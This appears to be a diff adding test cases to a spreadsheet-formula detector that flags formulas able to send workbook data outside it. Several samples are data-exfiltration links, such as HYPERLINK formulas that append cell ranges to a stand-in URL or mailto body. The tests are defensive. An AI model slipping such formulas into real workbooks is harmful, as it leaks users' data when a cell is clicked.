@@ -196,6 +196,16 @@ describe("which formulas reach outside the workbook", () => {
     // Tab with autocomplete's list open, or a cell left being edited: the name autocomplete may finish.
     for (const text of ["=W", "=web", "=A1&FILT", "=_xlfn.WEBS", "=1+serv", "=sum(a1)+service"]) expect([text, editReaches(text, false), editReaches(text, true)]).toEqual([text, false, true]);
     for (const text of ["John", "Total approx", "Totals (draft)", "=sum(a1:a3)", "=TEXT(A1,\"0\")", "=A1/2", "=VLOOKUP(A1,Rates,2,FALSE)", '=IF(A1>0,"web","")', "Call me", "42"]) expect([text, editReaches(text, false), editReaches(text, true)]).toEqual([text, false, false]);
+    // Round 19: a reference's column ($D$3, D$4) and a sheet's name (Serv!A1) are not names being typed.
+    for (const text of ["=probe!$D$3", "=$C$3+D$4", "=Call!A1", "=Data!$D$3:$D$9", "=SUM(Serv!A1)"]) expect([text, editReaches(text, false), editReaches(text, true)]).toEqual([text, false, false]);
+    for (const text of ["=probe!$D$3+webs", "=$D$3&serv"]) expect([text, editReaches(text, false), editReaches(text, true)]).toEqual([text, false, true]);
+  });
+
+  // Round 19: a link made from the workbook sends its data when the cell is clicked.
+  test("a HYPERLINK whose link is made from cells reaches out; one written out, or to a place in the workbook, does not", () => {
+    for (const text of ['=HYPERLINK(B1&A1)', '=HYPERLINK("mailto:x@example.com?body="&A1)', "=HYPERLINK(A1)", '=HYPERLINK(CONCAT("https://x.example/?",A1:A9),"go")', '=_xlfn.HYPERLINK(B2&"",1)', '=IF(A1,HYPERLINK("http://x/"&A2),"")']) expect([text, reachingFormula(text) !== undefined, editReaches(text, false)]).toEqual([text, true, true]);
+    // (One with "//" in it was refused before, as a file on another computer, and still is.)
+    for (const text of ['=HYPERLINK("mailto:help@example.com")', '=HYPERLINK("mailto:help@example.com",A1&" help")', '=HYPERLINK("#"&A1&"!A1",A1)', '=HYPERLINK("#Sheet2!A1")', '="HYPERLINK("&A1', "=hyperlinks(A1)"]) expect([text, reachingFormula(text) !== undefined, editReaches(text, false)]).toEqual([text, false, false]);
   });
 
   test("a long or crafted formula costs its length", () => {
